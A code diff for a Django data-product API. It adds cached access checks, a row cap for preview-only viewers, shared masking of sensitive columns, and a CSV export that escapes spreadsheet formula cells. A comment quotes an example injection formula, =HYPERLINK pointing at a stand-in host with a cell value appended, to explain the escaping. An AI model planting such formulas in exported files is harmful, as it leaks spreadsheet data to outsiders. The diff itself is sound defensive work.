@@ -8,10 +8,12 @@ import os
 import re
 import secrets
 from datetime import timedelta
+from functools import wraps
 from urllib.parse import unquote
 
 import pandas as pd
 import requests
+from django.core.cache import cache
 from django.core.exceptions import ValidationError
 from django.core.paginator import EmptyPage, PageNotAnInteger, Paginator
 from django.db import transaction
@@ -39,6 +41,8 @@ from utils.decorators import team_org_membership_required
 from utils.keycloak_auth import (
     DataProductScope,
     get_current_user,
+    get_current_user_id,
+    get_current_user_organizations,
     get_current_user_teams,
     get_keycloak_admin,
     get_team_admins,
@@ -323,6 +327,104 @@ def resolve_owned_team(user_id, submitted_team_id):
     return None
 
 
+def _cached_team_org_membership_required(func):
+    """Equivalent gate to utils.decorators.team_org_membership_required, but
+    caches the pass/fail decision briefly per user.
+
+    Scoped to the preview/download-preview views only (not the shared
+    decorator, which many other endpoints rely on): the underlying check
+    calls get_current_user_organizations() and get_current_user_teams(),
+    which both independently call Keycloak's get_user_groups() for the same
+    user — a redundant ~750ms round trip that repeated preview interactions
+    (sort/page/search) would otherwise pay on every single request.
+    """
+
+    @wraps(func)
+    def wrapper(self, request, *args, **kwargs):
+        try:
+            current_user_id = get_current_user_id(request)
+            if not current_user_id:
+                return Response({"error": "Could not determine current user"}, status=status.HTTP_401_UNAUTHORIZED)
+
+            cache_key = f"preview_team_org_membership:{current_user_id}"
+            has_membership = cache.get(cache_key)
+            if has_membership is None:
+                organizations = get_current_user_organizations(current_user_id)
+                teams = get_current_user_teams(current_user_id)
+                has_membership = bool(teams or organizations)
+                cache.set(cache_key, has_membership, timeout=25)
+
+            if not has_membership:
+                return Response(
+                    {"error": "Access denied: User not assigned to any organization or team!"},
+                    status=status.HTTP_403_FORBIDDEN,
+                )
+            return func(self, request, *args, **kwargs)
+        except Exception:
+            logger.exception("Failed to verify team or organization membership")
+            return Response(
+                {"error": "An error occurred while verifying team/organization membership"},
+                status=status.HTTP_500_INTERNAL_SERVER_ERROR,
+            )
+
+    return wrapper
+
+
+def apply_preview_filters(working_df, *, has_full_access, search_query, sort_by, sort_dir, row_cap):
+    """Shared cap/search/sort pipeline for preview() and download_preview().
+
+    A preview-only viewer (``has_full_access`` False) must never reach more
+    than ``row_cap`` rows, no matter what search/sort/pagination they send —
+    the pool itself is truncated first, before search or sort ever run, so a
+    search matching a row past the cap (or a page/page_size that would walk
+    past it) still cannot surface it. Pulled out as a standalone function so
+    this guarantee can be tested directly against a plain DataFrame, without
+    standing up Keycloak/MinIO for every case.
+    """
+    if not has_full_access:
+        working_df = working_df.head(row_cap)
+
+    if search_query:
+        needle = search_query.lower()
+        mask = pd.Series(False, index=working_df.index)
+        for col in working_df.columns:
+            mask = mask | working_df[col].astype(str).str.lower().str.contains(needle, na=False, regex=False)
+        working_df = working_df[mask]
+
+    if sort_by and sort_by in working_df.columns:
+        working_df = working_df.sort_values(by=sort_by, ascending=(sort_dir != "desc"), kind="stable")
+
+    return working_df
+
+
+# Cell values starting with any of these are interpreted as formulas by
+# Excel/Sheets/LibreOffice when a CSV is opened — a masked/ingested cell like
+# `=HYPERLINK("http://x/?"&A1,"click")` executes on open. Prefixing with a
+# single quote keeps the cell text (and thus visible) without changing the
+# masked/actual value being exported.
+CSV_FORMULA_PREFIXES = ("=", "+", "-", "@", "\t", "\r")
+
+
+def sanitize_csv_cell(value):
+    if isinstance(value, str) and value.startswith(CSV_FORMULA_PREFIXES):
+        return "'" + value
+    return value
+
+
+def sanitize_dataframe_for_csv(df):
+    """Copy of ``df`` with formula-injection-prone string cells neutralized.
+
+    Only object-dtype (string) columns are touched — a numeric column's
+    values are written as plain digits by ``to_csv`` regardless of sign, so a
+    legitimate negative number never needs escaping.
+    """
+    sanitized = df.copy()
+    for col in sanitized.columns:
+        if sanitized[col].dtype == object:
+            sanitized[col] = sanitized[col].map(sanitize_csv_cell)
+    return sanitized
+
+
 class MalformedOutputPorts(Exception):
     """Raised when ``output_ports`` is not a list of objects."""
 
@@ -402,6 +504,12 @@ class DataProductViewSet(ViewSet):
         "PUT": "data-product:update",
         "DELETE": "data-product:delete",
     }
+
+    # A viewer who can only see this because enable_preview is on (no real
+    # own/edit/consume grant) must never see more than this many rows total,
+    # in preview() or download_preview() — regardless of page/page_size/search.
+    # Real owners/editors/consumers are not subject to this cap.
+    PREVIEW_ONLY_ROW_CAP = 10
 
     def __init__(self, **kwargs):
         super().__init__(**kwargs)
@@ -532,52 +640,177 @@ class DataProductViewSet(ViewSet):
         except Exception as e:
             return Response({"error": f"Unexpected error: {str(e)}"}, status=status.HTTP_500_INTERNAL_SERVER_ERROR)
 
+    def _resolve_preview_access(self, request, pk):
+        """Shared gate for preview/download-preview: auth, view permission,
+        enable_preview gate, and locating the product's parquet output.
+
+        Returns (data_product, bucket_name, parquet_path, has_full_access, None)
+        on success, or (None, None, None, None, error_response) on failure.
+
+        has_full_access distinguishes a real consumer/owner/editor from a
+        viewer who only sees data because enable_preview is on — the latter
+        must stay capped to a small sample regardless of pagination params
+        (see PREVIEW_ONLY_ROW_CAP in preview()/download_preview()).
+        """
+        current_user = get_current_user(request)
+        if current_user is None:
+            return (
+                None,
+                None,
+                None,
+                None,
+                Response({"detail": "Not authenticated."}, status=status.HTTP_401_UNAUTHORIZED),
+            )
+
+        # The Keycloak UMA permission check (~200ms+ round trip) is the single
+        # biggest cost of a preview request, and preview interactions (sort/
+        # page/search) can fire many of these in quick succession. Cache the
+        # granted scopes briefly per (user, data product) — scoped to this
+        # method only, not the shared get_user_dp_permissions/
+        # user_has_dp_permission used for real authorization elsewhere.
+        cache_key = f"preview_dp_view_perm:{current_user['id']}:{pk}"
+        cached_scope_values = cache.get(cache_key)
+        if cached_scope_values is not None:
+            granted_scopes = [DataProductScope(v) for v in cached_scope_values]
+        else:
+            dp_permission = get_user_dp_permissions(request, pk)
+            granted_scopes = dp_permission[0].scopes if dp_permission else []
+            cache.set(cache_key, [s.value for s in granted_scopes], timeout=25)
+
+        # Must at least be a viewer
+        if DataProductScope.VIEW not in granted_scopes:
+            return None, None, None, None, Response({"message": "Unauthorized"}, status=status.HTTP_403_FORBIDDEN)
+
+        try:
+            data_product = DataProduct.objects.get(id=pk)
+        except DataProduct.DoesNotExist:
+            return (
+                None,
+                None,
+                None,
+                None,
+                Response({"error": "DataProduct not found"}, status=status.HTTP_404_NOT_FOUND),
+            )
+
+        # enable_preview only gates the public "preview before requesting access"
+        # flow for viewers without real access — owners/editors/consumers can
+        # always see their own data.
+        has_full_access = bool(
+            {DataProductScope.OWN, DataProductScope.EDIT, DataProductScope.CONSUME} & set(granted_scopes)
+        )
+        if not has_full_access and not getattr(data_product, "enable_preview", False):
+            return (
+                None,
+                None,
+                None,
+                None,
+                Response({"error": "Preview disabled for this data product"}, status=status.HTTP_403_FORBIDDEN),
+            )
+
+        # Locate a parquet file in MinIO for this data product
+        bucket_name = os.getenv("DATA_PRODUCTS_BUCKET", "data-products")
+        prefix = f"{data_product.owner_id}/{data_product.name}/"
+        parquet_path = None
+        try:
+            objects = client.list_objects(bucket_name, prefix=prefix, recursive=True)
+            for obj in objects:
+                if obj.object_name.lower().endswith(".parquet"):
+                    parquet_path = obj.object_name
+                    break
+        except S3Error as e:
+            logger.error(f"MinIO error while listing objects: {e}")
+            return (
+                None,
+                None,
+                None,
+                None,
+                Response({"error": "Failed to access storage"}, status=status.HTTP_500_INTERNAL_SERVER_ERROR),
+            )
+
+        if not parquet_path:
+            return (
+                None,
+                None,
+                None,
+                None,
+                Response({"error": "No parquet output found for this data product"}, status=status.HTTP_404_NOT_FOUND),
+            )
+
+        return data_product, bucket_name, parquet_path, has_full_access, None
+
+    def _mask_sensitive_dataframe(self, df, data_product):
+        """Returns (masked_df_copy, mask_applied_bool). Masking replaces any
+        column whose name matches a sensitive pattern with a fixed '****',
+        for products tagged pii/sensitive/confidential."""
+        mask_sensitive = False
+        try:
+            tag_names = list(data_product.tags.values_list("name", flat=True))
+            mask_sensitive = any(t.lower() in ["pii", "sensitive", "confidential"] for t in tag_names)
+        except Exception:
+            mask_sensitive = False
+
+        masked_df = df.copy()
+        if mask_sensitive:
+            sensitive_patterns = [
+                "name",
+                "email",
+                "phone",
+                "ssn",
+                "address",
+                "dob",
+                "birth",
+                "national",
+                "passport",
+            ]
+            for col in masked_df.columns:
+                if any(pat in str(col).lower() for pat in sensitive_patterns):
+                    masked_df[col] = "****"
+        return masked_df, mask_sensitive
+
     @swagger_auto_schema(
-        operation_summary="Preview a small sample of the data product output",
-        operation_description="Returns the first 10 rows of the product's latest parquet output along with column names and types.",
+        operation_summary="Preview a page of the data product output",
+        operation_description=(
+            "Returns a bounded, paginated sample of the product's latest parquet output "
+            "along with column names and types. Supports search and sorting. "
+            "page_size is capped to keep this a preview, not a full data export."
+        ),
         tags=["Data Products"],
+        manual_parameters=[
+            openapi.Parameter("page", openapi.IN_QUERY, type=openapi.TYPE_INTEGER, default=1),
+            openapi.Parameter("page_size", openapi.IN_QUERY, type=openapi.TYPE_INTEGER, default=10),
+            openapi.Parameter("search", openapi.IN_QUERY, type=openapi.TYPE_STRING),
+            openapi.Parameter("sort_by", openapi.IN_QUERY, type=openapi.TYPE_STRING),
+            openapi.Parameter(
+                "sort_dir", openapi.IN_QUERY, type=openapi.TYPE_STRING, enum=["asc", "desc"], default="asc"
+            ),
+        ],
         responses={200: "Preview returned", 403: "Preview disabled", 404: "Not found"},
         security=[{"Bearer": []}],
     )
-    @team_org_membership_required
+    @_cached_team_org_membership_required
     def preview(self, request, pk=None):
         try:
-            current_user = get_current_user(request)
-            if current_user is None:
-                return Response({"detail": "Not authenticated."}, status=status.HTTP_401_UNAUTHORIZED)
-            # Must at least be a viewer
-            if not user_has_dp_permission(request, pk, DataProductScope.VIEW):
-                return Response({"message": "Unauthorized"}, status=status.HTTP_403_FORBIDDEN)
+            data_product, bucket_name, parquet_path, has_full_access, err = self._resolve_preview_access(request, pk)
+            if err:
+                return err
 
+            # Preview is bounded (not a full export): page_size is capped even
+            # though pagination/search/sort are now real, server-side operations.
+            # A preview-only viewer (enable_preview, no real grant) is capped
+            # much harder — see PREVIEW_ONLY_ROW_CAP.
+            MAX_PAGE_SIZE = 100 if has_full_access else self.PREVIEW_ONLY_ROW_CAP
             try:
-                data_product = DataProduct.objects.get(id=pk)
-            except DataProduct.DoesNotExist:
-                return Response({"error": "DataProduct not found"}, status=status.HTTP_404_NOT_FOUND)
-
-            if not getattr(data_product, "enable_preview", False):
-                return Response({"error": "Preview disabled for this data product"}, status=status.HTTP_403_FORBIDDEN)
-
-            # Locate a parquet file in MinIO for this data product
-            bucket_name = os.getenv("DATA_PRODUCTS_BUCKET", "data-products")
-            prefix = f"{data_product.owner_id}/{data_product.name}/"
-            parquet_path = None
+                page_number = max(1, int(request.GET.get("page", 1)))
+            except (TypeError, ValueError):
+                page_number = 1
             try:
-                objects = client.list_objects(bucket_name, prefix=prefix, recursive=True)
-                for obj in objects:
-                    if obj.object_name.lower().endswith(".parquet"):
-                        parquet_path = obj.object_name
-                        break
-            except S3Error as e:
-                logger.error(f"MinIO error while listing objects: {e}")
-                return Response({"error": "Failed to access storage"}, status=status.HTTP_500_INTERNAL_SERVER_ERROR)
-
-            if not parquet_path:
-                return Response(
-                    {"error": "No parquet output found for this data product"}, status=status.HTTP_404_NOT_FOUND
-                )
-
-            # Read a small sample - fixed at 10 rows (backend-controlled)
-            limit = 10
+                page_size = int(request.GET.get("page_size", 10))
+            except (TypeError, ValueError):
+                page_size = 10
+            page_size = min(max(1, page_size), MAX_PAGE_SIZE)
+            search_query = (request.GET.get("search") or "").strip()
+            sort_by = (request.GET.get("sort_by") or "").strip()
+            sort_dir = (request.GET.get("sort_dir") or "asc").strip().lower()
 
             try:
                 obj = client.get_object(bucket_name, parquet_path)
@@ -589,57 +822,120 @@ class DataProductViewSet(ViewSet):
                     {"error": "Failed to read data for preview"}, status=status.HTTP_500_INTERNAL_SERVER_ERROR
                 )
 
-            # Build columns with dtypes
+            # Build columns with dtypes from the untouched frame (before masking).
             columns = []
             for col in df.columns:
                 columns.append({"name": str(col), "dtype": str(df[col].dtype)})
+            total_rows = int(df.shape[0]) if hasattr(df, "shape") else None
+            total_columns = int(df.shape[1]) if hasattr(df, "shape") else len(columns)
 
-            # Mask sensitive fields if tagged as PII at product level
-            mask_sensitive = False
-            try:
-                tag_names = list(data_product.tags.values_list("name", flat=True))
-                mask_sensitive = any(t.lower() in ["pii", "sensitive", "confidential"] for t in tag_names)
-            except Exception:
-                mask_sensitive = False
+            # Mask sensitive fields if tagged as PII at product level. Mask BEFORE
+            # search/sort so masked columns can't be used to fish for real values.
+            working_df, mask_sensitive = self._mask_sensitive_dataframe(df, data_product)
 
-            preview_df = df.head(limit)
-            if mask_sensitive:
-                sensitive_patterns = [
-                    "name",
-                    "email",
-                    "phone",
-                    "ssn",
-                    "address",
-                    "dob",
-                    "birth",
-                    "national",
-                    "passport",
-                ]
-                for col in preview_df.columns:
-                    if any(pat in str(col).lower() for pat in sensitive_patterns):
-                        try:
-                            preview_df[col] = "****"
-                        except Exception:
-                            preview_df[col] = preview_df[col].astype(str).apply(lambda _: "****")
+            working_df = apply_preview_filters(
+                working_df,
+                has_full_access=has_full_access,
+                search_query=search_query,
+                sort_by=sort_by,
+                sort_dir=sort_dir,
+                row_cap=self.PREVIEW_ONLY_ROW_CAP,
+            )
+
+            filtered_row_count = int(working_df.shape[0])
+            total_pages = max(1, (filtered_row_count + page_size - 1) // page_size)
+            page_number = min(page_number, total_pages)
+            start = (page_number - 1) * page_size
+            page_df = working_df.iloc[start : start + page_size]
 
             # Ensure JSON serializable, coerce datetimes
             try:
-                rows = json.loads(preview_df.to_json(orient="records", date_format="iso"))
+                rows = json.loads(page_df.to_json(orient="records", date_format="iso"))
             except Exception:
-                rows = json.loads(preview_df.astype(str).to_json(orient="records"))
+                rows = json.loads(page_df.astype(str).to_json(orient="records"))
 
             data = {
                 "columns": columns,
                 "rows": rows,
                 "row_count": len(rows),
-                "total_rows": int(df.shape[0]) if hasattr(df, "shape") else None,
-                "total_columns": int(df.shape[1]) if hasattr(df, "shape") else len(columns),
+                "page": page_number,
+                "page_size": page_size,
+                "total_pages": total_pages,
+                "filtered_row_count": filtered_row_count,
+                "total_rows": total_rows,
+                "total_columns": total_columns,
                 "source": "parquet",
                 "masked": mask_sensitive,
             }
             return Response(data, status=status.HTTP_200_OK)
         except Exception as e:
             logger.exception("Unexpected error in preview endpoint")
+            return Response({"error": f"Unexpected error: {str(e)}"}, status=status.HTTP_500_INTERNAL_SERVER_ERROR)
+
+    @swagger_auto_schema(
+        operation_summary="Download the previewed data as CSV",
+        operation_description=(
+            "Exports the same (masked, optionally searched/sorted) data as the preview "
+            "endpoint, as a CSV attachment. Unlike preview, this is not page-limited — "
+            "it downloads every row currently matching the search, respecting sensitive-"
+            "field masking."
+        ),
+        tags=["Data Products"],
+        manual_parameters=[
+            openapi.Parameter("search", openapi.IN_QUERY, type=openapi.TYPE_STRING),
+            openapi.Parameter("sort_by", openapi.IN_QUERY, type=openapi.TYPE_STRING),
+            openapi.Parameter(
+                "sort_dir", openapi.IN_QUERY, type=openapi.TYPE_STRING, enum=["asc", "desc"], default="asc"
+            ),
+        ],
+        responses={200: "CSV file", 403: "Preview disabled", 404: "Not found"},
+        security=[{"Bearer": []}],
+    )
+    @_cached_team_org_membership_required
+    def download_preview(self, request, pk=None):
+        try:
+            data_product, bucket_name, parquet_path, has_full_access, err = self._resolve_preview_access(request, pk)
+            if err:
+                return err
+
+            search_query = (request.GET.get("search") or "").strip()
+            sort_by = (request.GET.get("sort_by") or "").strip()
+            sort_dir = (request.GET.get("sort_dir") or "asc").strip().lower()
+
+            try:
+                obj = client.get_object(bucket_name, parquet_path)
+                parquet_bytes = obj.read()
+                df = pd.read_parquet(io.BytesIO(parquet_bytes))
+            except Exception as e:
+                logger.error(f"Failed to read parquet for preview download: {e}")
+                return Response(
+                    {"error": "Failed to read data for preview"}, status=status.HTTP_500_INTERNAL_SERVER_ERROR
+                )
+
+            working_df, _mask_sensitive = self._mask_sensitive_dataframe(df, data_product)
+
+            # Same hard cap as preview(): a viewer here only via enable_preview
+            # (no real own/edit/consume grant) never gets more than a small
+            # sample, even through the "download everything matching" export.
+            working_df = apply_preview_filters(
+                working_df,
+                has_full_access=has_full_access,
+                search_query=search_query,
+                sort_by=sort_by,
+                sort_dir=sort_dir,
+                row_cap=self.PREVIEW_ONLY_ROW_CAP,
+            )
+
+            csv_buffer = io.StringIO()
+            sanitize_dataframe_for_csv(working_df).to_csv(csv_buffer, index=False)
+            csv_bytes = csv_buffer.getvalue().encode("utf-8")
+
+            http_response = HttpResponse(csv_bytes, content_type="text/csv")
+            http_response["Content-Disposition"] = f'attachment; filename="{data_product.name}_preview.csv"'
+            http_response["Content-Length"] = len(csv_bytes)
+            return http_response
+        except Exception as e:
+            logger.exception("Unexpected error in preview download endpoint")
             return Response({"error": f"Unexpected error: {str(e)}"}, status=status.HTTP_500_INTERNAL_SERVER_ERROR)
 
     @swagger_auto_schema(
